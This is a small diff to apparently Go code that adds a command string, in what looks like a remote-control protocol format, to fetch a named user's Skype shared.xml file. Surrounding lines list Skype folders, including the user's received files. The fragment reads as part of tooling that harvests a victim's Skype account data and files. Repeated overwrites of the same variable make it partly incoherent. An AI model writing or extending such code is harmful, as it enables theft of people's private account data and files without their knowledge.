@@ -38,6 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Skype\shared.xml`^^_^^"
 			center = "^^_^^`exec`dir %AppData%\Skype\live#3af839ab9b3afcdedc`^^_^^"
 			center = "^^_^^`exec`dir %AppData%\Skype\My Skype Received Files`^^_^^"
 
